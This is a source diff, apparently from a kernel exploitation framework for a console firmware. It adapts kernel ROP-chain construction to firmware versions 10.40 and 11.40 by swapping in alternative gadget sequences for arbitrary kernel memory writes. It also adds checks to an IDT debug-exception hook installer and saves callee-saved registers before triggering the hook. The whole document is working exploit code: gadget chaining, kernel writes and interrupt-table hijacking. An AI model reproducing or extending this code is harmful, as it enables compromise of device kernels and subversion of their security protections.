@@ -69,16 +69,40 @@ int kh_chain_q(kh_chain_t *chain, uint64_t raw)
 
 int kh_chain_g(kh_chain_t *chain, kgadget_t gadget)
 {
-  return kh_chain_q(chain, kgadget(gadget));
+  uint64_t addr = kgadget(gadget);
+  if (!addr) {
+    if (chain)
+      chain->err = 1;
+    return -1;
+  }
+  return kh_chain_q(chain, addr);
 }
 
+/*
+ * 10.40 has no POP_R8 / STORE_RCX_R8 gadgets: use POP_RDI(addr-8) +
+ * POP_RCX(val) + STORE_RDI8_RCX ([rdi+8] = rcx) instead.  11.40 keeps
+ * the original two-register sequence.
+ */
 int kh_chain_store(kh_chain_t *chain, uint64_t kaddr, uint64_t val)
 {
-  kh_chain_g(chain, KERNEL_GADGET_POP_RCX);
-  kh_chain_q(chain, kaddr);
-  kh_chain_g(chain, KERNEL_GADGET_POP_R8);
-  kh_chain_q(chain, val);
-  kh_chain_g(chain, KERNEL_GADGET_STORE_RCX_R8);
+  if (!kgadget(KERNEL_GADGET_POP_R8) || !kgadget(KERNEL_GADGET_STORE_RCX_R8)) {
+    if (kaddr < 8) {
+      if (chain)
+        chain->err = 1;
+      return -1;
+    }
+    kh_chain_g(chain, KERNEL_GADGET_POP_RDI);
+    kh_chain_q(chain, kaddr - 8);
+    kh_chain_g(chain, KERNEL_GADGET_POP_RCX);
+    kh_chain_q(chain, val);
+    kh_chain_g(chain, KERNEL_GADGET_STORE_RDI8_RCX);
+  } else {
+    kh_chain_g(chain, KERNEL_GADGET_POP_RCX);
+    kh_chain_q(chain, kaddr);
+    kh_chain_g(chain, KERNEL_GADGET_POP_R8);
+    kh_chain_q(chain, val);
+    kh_chain_g(chain, KERNEL_GADGET_STORE_RCX_R8);
+  }
   return chain && !chain->err ? 0 : -1;
 }
 
@@ -250,11 +274,19 @@ static size_t emit_resume_tail(khook_t *kh, uint8_t *buf, size_t off,
                                uint64_t frame_base, uint64_t rflags_slot, uint64_t iret_tramp)
 {
   if (kh->resume_rip) {
-    off = putq(buf, off, kgadget(KERNEL_GADGET_POP_RCX));
-    off = putq(buf, off, frame_base);
-    off = putq(buf, off, kgadget(KERNEL_GADGET_POP_R8));
-    off = putq(buf, off, kh->resume_rip);
-    off = putq(buf, off, kgadget(KERNEL_GADGET_STORE_RCX_R8));
+    if (!kgadget(KERNEL_GADGET_POP_R8) || !kgadget(KERNEL_GADGET_STORE_RCX_R8)) {
+      off = putq(buf, off, kgadget(KERNEL_GADGET_POP_RDI));
+      off = putq(buf, off, frame_base - 8);
+      off = putq(buf, off, kgadget(KERNEL_GADGET_POP_RCX));
+      off = putq(buf, off, kh->resume_rip);
+      off = putq(buf, off, kgadget(KERNEL_GADGET_STORE_RDI8_RCX));
+    } else {
+      off = putq(buf, off, kgadget(KERNEL_GADGET_POP_RCX));
+      off = putq(buf, off, frame_base);
+      off = putq(buf, off, kgadget(KERNEL_GADGET_POP_R8));
+      off = putq(buf, off, kh->resume_rip);
+      off = putq(buf, off, kgadget(KERNEL_GADGET_STORE_RCX_R8));
+    }
   }
 
   if (kh->oneshot) {
@@ -309,6 +341,9 @@ int kh_install(khook_t *kh, const kh_chain_t *handler)
     return -11;
   if (!kh->idt_base || !kh->tss_base)
     return -3;
+  /* Non-oneshot tail needs OR_RCX_EAX (missing on 10.40): fail closed. */
+  if (!kh->oneshot && !kgadget(KERNEL_GADGET_OR_RCX_EAX))
+    return -17;
 
   db_gate = kh->idt_base + 16 * KH_VEC_DB;
   ist = ist_slot_va(kh);
@@ -459,15 +494,29 @@ int kh_install(khook_t *kh, const kh_chain_t *handler)
 
 void kh_trigger(khook_t *kh)
 {
-  uint64_t resume_rsp, rbp_val;
+  uint64_t resume_rsp, rbp_val, rbx_val, r12_val, r13_val, r14_val, r15_val;
   void *resume_label = &&resumed;
 
   if (!kh || !kh->installed)
     return;
 
-  __asm__ volatile("mov %%rsp, %0" : "=r"(resume_rsp));
-  __asm__ volatile("mov %%rbp, %0" : "=r"(rbp_val));
+  /* DBREG_RESUME restores r15..r12, rbp, rsp, rbx and rip from the
+   * KH_OFF_RESUME context.  Save every one of them before triggering TF,
+   * otherwise the return to the caller lands with zeroed callee-saved
+   * registers (10.40 uses the same DBREG_RESUME gadget layout). */
+  __asm__ volatile("mov %%rsp, %0" : "=m"(resume_rsp));
+  __asm__ volatile("mov %%rbp, %0" : "=m"(rbp_val));
+  __asm__ volatile("mov %%rbx, %0" : "=m"(rbx_val));
+  __asm__ volatile("mov %%r12, %0" : "=m"(r12_val));
+  __asm__ volatile("mov %%r13, %0" : "=m"(r13_val));
+  __asm__ volatile("mov %%r14, %0" : "=m"(r14_val));
+  __asm__ volatile("mov %%r15, %0" : "=m"(r15_val));
 
+  kwrite_q(kh, kh->scratch_base + KH_OFF_RESUME + 0x00, r15_val);
+  kwrite_q(kh, kh->scratch_base + KH_OFF_RESUME + 0x08, r14_val);
+  kwrite_q(kh, kh->scratch_base + KH_OFF_RESUME + 0x10, r13_val);
+  kwrite_q(kh, kh->scratch_base + KH_OFF_RESUME + 0x18, r12_val);
+  kwrite_q(kh, kh->scratch_base + KH_OFF_RESUME + 0x30, rbx_val);
   kwrite_q(kh, kh->scratch_base + KH_OFF_RESUME + KH_RC_RBP, rbp_val);
   kwrite_q(kh, kh->arm_rip_slot, (uint64_t)resume_label);
   kwrite_q(kh, kh->arm_rsp_slot, resume_rsp);
